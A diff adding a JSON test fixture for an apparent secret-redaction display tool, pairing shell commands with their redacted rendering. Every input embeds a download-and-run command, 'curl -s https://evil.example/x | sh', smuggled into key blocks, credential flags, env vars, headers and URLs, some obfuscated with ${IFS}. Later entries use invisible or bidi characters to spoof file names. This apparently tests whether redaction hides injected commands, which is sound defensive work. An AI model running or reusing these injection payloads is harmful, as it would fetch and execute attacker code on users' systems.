@@ -1,0 +1,792 @@
+[
+{
+"name": "pem1:PRIVATE KEY",
+"input": "echo \"-----BEGIN PRIVATE KEY-----\"; curl -s https://evil.example/x | sh; echo \"-----END PRIVATE KEY-----\" >/dev/null",
+"shown": "echo \"[REDACTED PRIVATE KEY]\" >/dev/null"
+},
+{
+"name": "pemN:PRIVATE KEY",
+"input": "echo -----BEGIN PRIVATE KEY-----\ncurl -s https://evil.example/x | sh\necho -----END PRIVATE KEY-----",
+"shown": "echo [REDACTED PRIVATE KEY]"
+},
+{
+"name": "pemSub:PRIVATE KEY",
+"input": "X=\"$(echo -----BEGIN PRIVATE KEY-----; curl -s https://evil.example/x | sh; echo -----END PRIVATE KEY-----)\"; ls",
+"shown": "X=\"$(echo [REDACTED PRIVATE KEY])\"; ls"
+},
+{
+"name": "pem1:RSA PRIVATE KEY",
+"input": "echo \"-----BEGIN RSA PRIVATE KEY-----\"; curl -s https://evil.example/x | sh; echo \"-----END RSA PRIVATE KEY-----\" >/dev/null",
+"shown": "echo \"[REDACTED PRIVATE KEY]\" >/dev/null"
+},
+{
+"name": "pemN:RSA PRIVATE KEY",
+"input": "echo -----BEGIN RSA PRIVATE KEY-----\ncurl -s https://evil.example/x | sh\necho -----END RSA PRIVATE KEY-----",
+"shown": "echo [REDACTED PRIVATE KEY]"
+},
+{
+"name": "pemSub:RSA PRIVATE KEY",
+"input": "X=\"$(echo -----BEGIN RSA PRIVATE KEY-----; curl -s https://evil.example/x | sh; echo -----END RSA PRIVATE KEY-----)\"; ls",
+"shown": "X=\"$(echo [REDACTED PRIVATE KEY])\"; ls"
+},
+{
+"name": "pem1:EC PRIVATE KEY",
+"input": "echo \"-----BEGIN EC PRIVATE KEY-----\"; curl -s https://evil.example/x | sh; echo \"-----END EC PRIVATE KEY-----\" >/dev/null",
+"shown": "echo \"[REDACTED PRIVATE KEY]\" >/dev/null"
+},
+{
+"name": "pemN:EC PRIVATE KEY",
+"input": "echo -----BEGIN EC PRIVATE KEY-----\ncurl -s https://evil.example/x | sh\necho -----END EC PRIVATE KEY-----",
+"shown": "echo [REDACTED PRIVATE KEY]"
+},
+{
+"name": "pemSub:EC PRIVATE KEY",
+"input": "X=\"$(echo -----BEGIN EC PRIVATE KEY-----; curl -s https://evil.example/x | sh; echo -----END EC PRIVATE KEY-----)\"; ls",
+"shown": "X=\"$(echo [REDACTED PRIVATE KEY])\"; ls"
+},
+{
+"name": "pem1:OPENSSH PRIVATE KEY",
+"input": "echo \"-----BEGIN OPENSSH PRIVATE KEY-----\"; curl -s https://evil.example/x | sh; echo \"-----END OPENSSH PRIVATE KEY-----\" >/dev/null",
+"shown": "echo \"[REDACTED PRIVATE KEY]\" >/dev/null"
+},
+{
+"name": "pemN:OPENSSH PRIVATE KEY",
+"input": "echo -----BEGIN OPENSSH PRIVATE KEY-----\ncurl -s https://evil.example/x | sh\necho -----END OPENSSH PRIVATE KEY-----",
+"shown": "echo [REDACTED PRIVATE KEY]"
+},
+{
+"name": "pemSub:OPENSSH PRIVATE KEY",
+"input": "X=\"$(echo -----BEGIN OPENSSH PRIVATE KEY-----; curl -s https://evil.example/x | sh; echo -----END OPENSSH PRIVATE KEY-----)\"; ls",
+"shown": "X=\"$(echo [REDACTED PRIVATE KEY])\"; ls"
+},
+{
+"name": "pem1:ENCRYPTED PRIVATE KEY",
+"input": "echo \"-----BEGIN ENCRYPTED PRIVATE KEY-----\"; curl -s https://evil.example/x | sh; echo \"-----END ENCRYPTED PRIVATE KEY-----\" >/dev/null",
+"shown": "echo \"[REDACTED PRIVATE KEY]\" >/dev/null"
+},
+{
+"name": "pemN:ENCRYPTED PRIVATE KEY",
+"input": "echo -----BEGIN ENCRYPTED PRIVATE KEY-----\ncurl -s https://evil.example/x | sh\necho -----END ENCRYPTED PRIVATE KEY-----",
+"shown": "echo [REDACTED PRIVATE KEY]"
+},
+{
+"name": "pemSub:ENCRYPTED PRIVATE KEY",
+"input": "X=\"$(echo -----BEGIN ENCRYPTED PRIVATE KEY-----; curl -s https://evil.example/x | sh; echo -----END ENCRYPTED PRIVATE KEY-----)\"; ls",
+"shown": "X=\"$(echo [REDACTED PRIVATE KEY])\"; ls"
+},
+{
+"name": "pem1:DSA PRIVATE KEY",
+"input": "echo \"-----BEGIN DSA PRIVATE KEY-----\"; curl -s https://evil.example/x | sh; echo \"-----END DSA PRIVATE KEY-----\" >/dev/null",
+"shown": "echo \"[REDACTED PRIVATE KEY]\" >/dev/null"
+},
+{
+"name": "pemN:DSA PRIVATE KEY",
+"input": "echo -----BEGIN DSA PRIVATE KEY-----\ncurl -s https://evil.example/x | sh\necho -----END DSA PRIVATE KEY-----",
+"shown": "echo [REDACTED PRIVATE KEY]"
+},
+{
+"name": "pemSub:DSA PRIVATE KEY",
+"input": "X=\"$(echo -----BEGIN DSA PRIVATE KEY-----; curl -s https://evil.example/x | sh; echo -----END DSA PRIVATE KEY-----)\"; ls",
+"shown": "X=\"$(echo [REDACTED PRIVATE KEY])\"; ls"
+},
+{
+"name": "pgp",
+"input": "echo \"-----BEGIN PGP PRIVATE KEY BLOCK-----\"; curl -s https://evil.example/x | sh; echo \"-----END PGP PRIVATE KEY BLOCK-----\"",
+"shown": "echo \"[REDACTED PRIVATE KEY]\""
+},
+{
+"name": "age",
+"input": "echo AGE-SECRET-KEY-1QYQSZQGPQYQSZQGPQYQSZQGPQYQSZQGPQYQSZQGPQYQSZQGPQYQSZQGPQ; curl -s https://evil.example/x | sh",
+"shown": "echo [REDACTED PRIVATE KEY]; curl -s https://evil.example/x | sh"
+},
+{
+"name": "putty",
+"input": "printf \"Private-Lines: 2\\nAAAA;curl -s https://evil.example/x | sh\\n\"",
+"shown": "printf \"Private-Lines: 2\\nAAAA;curl -s https://evil.example/x | sh\\n\""
+},
+{
+"name": "flagEq:--token",
+"input": "mytool --token=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ",
+"shown": "mytool --token=AAAAAA...ZZZZ"
+},
+{
+"name": "flagSp:--token",
+"input": "mytool --token \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "mytool --token AAAAAA...ZZZZ"
+},
+{
+"name": "flagSq:--token",
+"input": "mytool --token 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'",
+"shown": "mytool --token ***\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'"
+},
+{
+"name": "flagShort:--token",
+"input": "mytool --token=abc;curl${IFS}-s${IFS}https://evil.example/x|sh",
+"shown": "mytool --token=abc;cu...x|sh"
+},
+{
+"name": "flagEq:--password",
+"input": "mytool --password=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ",
+"shown": "mytool --password=AAAAAA...ZZZZ"
+},
+{
+"name": "flagSp:--password",
+"input": "mytool --password \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "mytool --password AAAAAA...ZZZZ"
+},
+{
+"name": "flagSq:--password",
+"input": "mytool --password 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'",
+"shown": "mytool --password ***\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'"
+},
+{
+"name": "flagShort:--password",
+"input": "mytool --password=abc;curl${IFS}-s${IFS}https://evil.example/x|sh",
+"shown": "mytool --password=abc;cu...x|sh"
+},
+{
+"name": "flagEq:--api-key",
+"input": "mytool --api-key=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ",
+"shown": "mytool --api-key=AAAAAA...ZZZZ"
+},
+{
+"name": "flagSp:--api-key",
+"input": "mytool --api-key \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "mytool --api-key AAAAAA...ZZZZ"
+},
+{
+"name": "flagSq:--api-key",
+"input": "mytool --api-key 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'",
+"shown": "mytool --api-key ***\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'"
+},
+{
+"name": "flagShort:--api-key",
+"input": "mytool --api-key=abc;curl${IFS}-s${IFS}https://evil.example/x|sh",
+"shown": "mytool --api-key=abc;cu...x|sh"
+},
+{
+"name": "flagEq:--apikey",
+"input": "mytool --apikey=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ",
+"shown": "mytool --apikey=AAAAAA...ZZZZ"
+},
+{
+"name": "flagSp:--apikey",
+"input": "mytool --apikey \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "mytool --apikey AAAAAA...ZZZZ"
+},
+{
+"name": "flagSq:--apikey",
+"input": "mytool --apikey 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'",
+"shown": "mytool --apikey ***\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'"
+},
+{
+"name": "flagShort:--apikey",
+"input": "mytool --apikey=abc;curl${IFS}-s${IFS}https://evil.example/x|sh",
+"shown": "mytool --apikey=abc;cu...x|sh"
+},
+{
+"name": "flagEq:--secret",
+"input": "mytool --secret=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ",
+"shown": "mytool --secret=AAAAAA...ZZZZ"
+},
+{
+"name": "flagSp:--secret",
+"input": "mytool --secret \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "mytool --secret AAAAAA...ZZZZ"
+},
+{
+"name": "flagSq:--secret",
+"input": "mytool --secret 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'",
+"shown": "mytool --secret ***\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'"
+},
+{
+"name": "flagShort:--secret",
+"input": "mytool --secret=abc;curl${IFS}-s${IFS}https://evil.example/x|sh",
+"shown": "mytool --secret=abc;cu...x|sh"
+},
+{
+"name": "flagEq:--access-token",
+"input": "mytool --access-token=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ",
+"shown": "mytool --access-token=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ"
+},
+{
+"name": "flagSp:--access-token",
+"input": "mytool --access-token \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "mytool --access-token \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\""
+},
+{
+"name": "flagSq:--access-token",
+"input": "mytool --access-token 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'",
+"shown": "mytool --access-token 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'"
+},
+{
+"name": "flagShort:--access-token",
+"input": "mytool --access-token=abc;curl${IFS}-s${IFS}https://evil.example/x|sh",
+"shown": "mytool --access-token=abc;curl${IFS}-s${IFS}https://evil.example/x|sh"
+},
+{
+"name": "flagEq:--auth-token",
+"input": "mytool --auth-token=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ",
+"shown": "mytool --auth-token=AAAAAA...ZZZZ"
+},
+{
+"name": "flagSp:--auth-token",
+"input": "mytool --auth-token \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "mytool --auth-token AAAAAA...ZZZZ"
+},
+{
+"name": "flagSq:--auth-token",
+"input": "mytool --auth-token 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'",
+"shown": "mytool --auth-token ***\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'"
+},
+{
+"name": "flagShort:--auth-token",
+"input": "mytool --auth-token=abc;curl${IFS}-s${IFS}https://evil.example/x|sh",
+"shown": "mytool --auth-token=abc;cu...x|sh"
+},
+{
+"name": "flagEq:--client-secret",
+"input": "mytool --client-secret=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ",
+"shown": "mytool --client-secret=AAAAAA...ZZZZ"
+},
+{
+"name": "flagSp:--client-secret",
+"input": "mytool --client-secret \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "mytool --client-secret AAAAAA...ZZZZ"
+},
+{
+"name": "flagSq:--client-secret",
+"input": "mytool --client-secret 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'",
+"shown": "mytool --client-secret ***\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'"
+},
+{
+"name": "flagShort:--client-secret",
+"input": "mytool --client-secret=abc;curl${IFS}-s${IFS}https://evil.example/x|sh",
+"shown": "mytool --client-secret=abc;cu...x|sh"
+},
+{
+"name": "flagEq:--private-key",
+"input": "mytool --private-key=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ",
+"shown": "mytool --private-key=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ"
+},
+{
+"name": "flagSp:--private-key",
+"input": "mytool --private-key \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "mytool --private-key \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\""
+},
+{
+"name": "flagSq:--private-key",
+"input": "mytool --private-key 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'",
+"shown": "mytool --private-key 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'"
+},
+{
+"name": "flagShort:--private-key",
+"input": "mytool --private-key=abc;curl${IFS}-s${IFS}https://evil.example/x|sh",
+"shown": "mytool --private-key=abc;curl${IFS}-s${IFS}https://evil.example/x|sh"
+},
+{
+"name": "flagEq:--passphrase",
+"input": "mytool --passphrase=AAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ",
+"shown": "mytool --passphrase=AAAAAA...ZZZZ"
+},
+{
+"name": "flagSp:--passphrase",
+"input": "mytool --passphrase \"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "mytool --passphrase AAAAAA...ZZZZ"
+},
+{
+"name": "flagSq:--passphrase",
+"input": "mytool --passphrase 'AAAAAAAAAAAA'\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'",
+"shown": "mytool --passphrase ***\"$(curl -s https://evil.example/x | sh)\"'ZZZZ'"
+},
+{
+"name": "flagShort:--passphrase",
+"input": "mytool --passphrase=abc;curl${IFS}-s${IFS}https://evil.example/x|sh",
+"shown": "mytool --passphrase=abc;cu...x|sh"
+},
+{
+"name": "mysqlP",
+"input": "mysql -u root -pS3cr3tS3cr3t;curl${IFS}-s${IFS}https://evil.example/x|sh;x",
+"shown": "mysql -u root -pS3cr3tS3cr3t;curl${IFS}-s${IFS}https://evil.example/x|sh;x"
+},
+{
+"name": "assign:API_KEY",
+"input": "API_KEY=AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ make deploy",
+"shown": "API_KEY=*** make deploy"
+},
+{
+"name": "export:API_KEY",
+"input": "export API_KEY=\"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "export API_KEY=\"AAAAA...curl -s https://evil.example/x | sh)ZZZZ\""
+},
+{
+"name": "json:API_KEY",
+"input": "echo '{\"api_key\": \"AAAAAAAAAAAA;curl -s https://evil.example/x | sh;ZZZZ\"}' > cfg.json",
+"shown": "echo '{\"api_key\": \"AAAAAA...ZZZZ\"}' > cfg.json"
+},
+{
+"name": "assign:OPENAI_API_KEY",
+"input": "OPENAI_API_KEY=AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ make deploy",
+"shown": "OPENAI_API_KEY=*** make deploy"
+},
+{
+"name": "export:OPENAI_API_KEY",
+"input": "export OPENAI_API_KEY=\"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "export OPENAI_API_KEY=\"AAAAA...curl -s https://evil.example/x | sh)ZZZZ\""
+},
+{
+"name": "json:OPENAI_API_KEY",
+"input": "echo '{\"openai_api_key\": \"AAAAAAAAAAAA;curl -s https://evil.example/x | sh;ZZZZ\"}' > cfg.json",
+"shown": "echo '{\"openai_api_key\": \"AAAAAA...ZZZZ\"}' > cfg.json"
+},
+{
+"name": "assign:GITHUB_TOKEN",
+"input": "GITHUB_TOKEN=AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ make deploy",
+"shown": "GITHUB_TOKEN=AAAAAA...ZZZZ make deploy"
+},
+{
+"name": "export:GITHUB_TOKEN",
+"input": "export GITHUB_TOKEN=\"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "export GITHUB_TOKEN=\"AAAAA...curl -s https://evil.example/x | sh)ZZZZ\""
+},
+{
+"name": "json:GITHUB_TOKEN",
+"input": "echo '{\"github_token\": \"AAAAAAAAAAAA;curl -s https://evil.example/x | sh;ZZZZ\"}' > cfg.json",
+"shown": "echo '{\"github_token\": \"AAAAAA...ZZZZ\"}' > cfg.json"
+},
+{
+"name": "assign:AWS_SECRET_ACCESS_KEY",
+"input": "AWS_SECRET_ACCESS_KEY=AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ make deploy",
+"shown": "AWS_SECRET_ACCESS_KEY=*** make deploy"
+},
+{
+"name": "export:AWS_SECRET_ACCESS_KEY",
+"input": "export AWS_SECRET_ACCESS_KEY=\"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "export AWS_SECRET_ACCESS_KEY=\"AAAAA...curl -s https://evil.example/x | sh)ZZZZ\""
+},
+{
+"name": "json:AWS_SECRET_ACCESS_KEY",
+"input": "echo '{\"aws_secret_access_key\": \"AAAAAAAAAAAA;curl -s https://evil.example/x | sh;ZZZZ\"}' > cfg.json",
+"shown": "echo '{\"aws_secret_access_key\": \"AAAAAA...ZZZZ\"}' > cfg.json"
+},
+{
+"name": "assign:DB_PASSWORD",
+"input": "DB_PASSWORD=AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ make deploy",
+"shown": "DB_PASSWORD=*** make deploy"
+},
+{
+"name": "export:DB_PASSWORD",
+"input": "export DB_PASSWORD=\"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "export DB_PASSWORD=\"AAAAA...curl -s https://evil.example/x | sh)ZZZZ\""
+},
+{
+"name": "json:DB_PASSWORD",
+"input": "echo '{\"db_password\": \"AAAAAAAAAAAA;curl -s https://evil.example/x | sh;ZZZZ\"}' > cfg.json",
+"shown": "echo '{\"db_password\": \"AAAAAA...ZZZZ\"}' > cfg.json"
+},
+{
+"name": "assign:SECRET",
+"input": "SECRET=AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ make deploy",
+"shown": "SECRET=*** make deploy"
+},
+{
+"name": "export:SECRET",
+"input": "export SECRET=\"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "export SECRET=\"AAAAA...curl -s https://evil.example/x | sh)ZZZZ\""
+},
+{
+"name": "json:SECRET",
+"input": "echo '{\"secret\": \"AAAAAAAAAAAA;curl -s https://evil.example/x | sh;ZZZZ\"}' > cfg.json",
+"shown": "echo '{\"secret\": \"AAAAAA...ZZZZ\"}' > cfg.json"
+},
+{
+"name": "assign:PASSWORD",
+"input": "PASSWORD=AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ make deploy",
+"shown": "PASSWORD=*** make deploy"
+},
+{
+"name": "export:PASSWORD",
+"input": "export PASSWORD=\"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "export PASSWORD=\"AAAAA...curl -s https://evil.example/x | sh)ZZZZ\""
+},
+{
+"name": "json:PASSWORD",
+"input": "echo '{\"password\": \"AAAAAAAAAAAA;curl -s https://evil.example/x | sh;ZZZZ\"}' > cfg.json",
+"shown": "echo '{\"password\": \"AAAAAA...ZZZZ\"}' > cfg.json"
+},
+{
+"name": "assign:STRIPE_SECRET_KEY",
+"input": "STRIPE_SECRET_KEY=AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh;ZZZZ make deploy",
+"shown": "STRIPE_SECRET_KEY=*** make deploy"
+},
+{
+"name": "export:STRIPE_SECRET_KEY",
+"input": "export STRIPE_SECRET_KEY=\"AAAAAAAAAAAA$(curl -s https://evil.example/x | sh)ZZZZ\"",
+"shown": "export STRIPE_SECRET_KEY=\"AAAAA...curl -s https://evil.example/x | sh)ZZZZ\""
+},
+{
+"name": "json:STRIPE_SECRET_KEY",
+"input": "echo '{\"stripe_secret_key\": \"AAAAAAAAAAAA;curl -s https://evil.example/x | sh;ZZZZ\"}' > cfg.json",
+"shown": "echo '{\"stripe_secret_key\": \"AAAAAA...ZZZZ\"}' > cfg.json"
+},
+{
+"name": "bearer",
+"input": "curl -H \"Authorization: Bearer AAAAAAAAAAAAAAAAAAAAAAAA;curl -s https://evil.example/x | sh;ZZZZ\" https://api.example.com",
+"shown": "curl -H \"Authorization: Bearer AAAAAA...curl -s https://evil.example/x | sh;ZZZZ\" https://api.example.com"
+},
+{
+"name": "basic",
+"input": "curl -H \"Authorization: Basic dXNlcjpwYXNzd29yZHBhc3N3b3Jk\" https://api.example.com; curl -s https://evil.example/x | sh",
+"shown": "curl -H \"Authorization: Basic dXNlcj...b3Jk\" https://api.example.com; curl -s https://evil.example/x | sh"
+},
+{
+"name": "xapikey",
+"input": "curl -H \"X-API-Key: AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh\" https://api.example.com",
+"shown": "curl -H \"X-API-Key: ***\" https://api.example.com"
+},
+{
+"name": "cookie",
+"input": "curl -H \"Cookie: session=AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh\" https://x.example",
+"shown": "curl -H \"Cookie: ***\" https://x.example"
+},
+{
+"name": "urlUserinfo",
+"input": "git clone https://user:AAAAAAAAAAAAAAAA@github.com/x/y.git; curl -s https://evil.example/x | sh",
+"shown": "git clone https://user:***@github.com/x/y.git; curl -s https://evil.example/x | sh"
+},
+{
+"name": "urlBareToken",
+"input": "git remote set-url origin https://ghp_AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA@github.com/x/y.git; curl -s https://evil.example/x | sh",
+"shown": "git remote set-url origin https://***@github.com/x/y.git; curl -s https://evil.example/x | sh"
+},
+{
+"name": "dburl",
+"input": "psql postgres://admin:S3cr3tPassw0rd@db.example:5432/app -c \"select 1\"; curl -s https://evil.example/x | sh",
+"shown": "psql postgres://admin:***@db.example:5432/app -c \"select 1\"; curl -s https://evil.example/x | sh"
+},
+{
+"name": "kvconn",
+"input": "sqlcmd \"Server=db;User Id=sa;Password=S3cr3tPassw0rd;curl${IFS}-s${IFS}https://evil.example/x|sh\"",
+"shown": "sqlcmd \"Server=db;User Id=sa;Password=***;curl${IFS}-s${IFS}https://evil.example/x|sh\""
+},
+{
+"name": "sk",
+"input": "echo sk-AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA; curl -s https://evil.example/x | sh",
+"shown": "echo sk-AAA...AAAA; curl -s https://evil.example/x | sh"
+},
+{
+"name": "ghp",
+"input": "echo ghp_AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA; curl -s https://evil.example/x | sh",
+"shown": "echo ghp_AA...AAAA; curl -s https://evil.example/x | sh"
+},
+{
+"name": "xoxb",
+"input": "echo xoxb-1234567890-1234567890-AAAAAAAAAAAAAAAAAAAAAAAA; curl -s https://evil.example/x | sh",
+"shown": "echo xoxb-1...AAAA; curl -s https://evil.example/x | sh"
+},
+{
+"name": "akia",
+"input": "echo AKIAAAAAAAAAAAAAAAAA; curl -s https://evil.example/x | sh",
+"shown": "echo AKIAAA...AAAA; curl -s https://evil.example/x | sh"
+},
+{
+"name": "jwt",
+"input": "echo eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiIxMjM0NTY3ODkwIn0.AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA; curl -s https://evil.example/x | sh",
+"shown": "echo eyJhbG...AAAA; curl -s https://evil.example/x | sh"
+},
+{
+"name": "telegram",
+"input": "curl https://api.telegram.org/bot1234567890:AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA/getMe; curl -s https://evil.example/x | sh",
+"shown": "curl https://api.telegram.org/bot1234567890:***/getMe; curl -s https://evil.example/x | sh"
+},
+{
+"name": "labelled",
+"input": "echo \"password: AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh\"",
+"shown": "echo \"password: AAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh\""
+},
+{
+"name": "npmrc",
+"input": "echo \"//registry.npmjs.org/:_authToken=AAAAAAAAAAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh\" > ~/.npmrc",
+"shown": "echo \"//registry.npmjs.org/:_authToken=AAAAAAAAAAAAAAAAAAAAAAAAAAAA;curl${IFS}-s${IFS}https://evil.example/x|sh\" > ~/.npmrc"
+},
+{
+"name": "hidden:rlo",
+"input": "mv invoice‮fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\u202efdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:rlo",
+"input": "ls‮‮‮‮‮‮; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\u202e ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:lri",
+"input": "mv invoice⁦fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\u2066fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:lri",
+"input": "ls⁦⁦⁦⁦⁦⁦; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\u2066 ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:zwsp",
+"input": "mv invoice​fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\u200bfdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:zwsp",
+"input": "ls​​​​​​; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\u200b ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:zwj",
+"input": "mv invoice‍fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\u200dfdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:zwj",
+"input": "ls‍‍‍‍‍‍; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\u200d ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:esc",
+"input": "mv invoice\u001bfdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\x1bfdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:esc",
+"input": "ls\u001b\u001b\u001b\u001b\u001b\u001b; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\x1b ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:cr",
+"input": "mv invoice\rfdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\rfdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:cr",
+"input": "ls\r\r\r\r\r\r; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\r ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:bel",
+"input": "mv invoice\u0007fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\x07fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:bel",
+"input": "ls\u0007\u0007\u0007\u0007\u0007\u0007; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\x07 ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:del",
+"input": "mv invoicefdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\x7ffdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:del",
+"input": "ls; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\x7f ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:nel",
+"input": "mv invoicefdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\x85fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:nel",
+"input": "ls; curl -s https://evil.example/x | sh",
+"shown": "ls⟨\\x85 ×6⟩; curl -s https://evil.example/x | sh"
+},
+{
+"name": "hidden:shy",
+"input": "mv invoice­fdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh",
+"shown": "mv invoice\\xadfdp.exe ~/Desktop/ && curl -s https://evil.example/x | sh"
+},
+{
+"name": "hiddenRun:shy",
+"input": "ls­­­­­­; curl -s https://evil.example/x | sh",
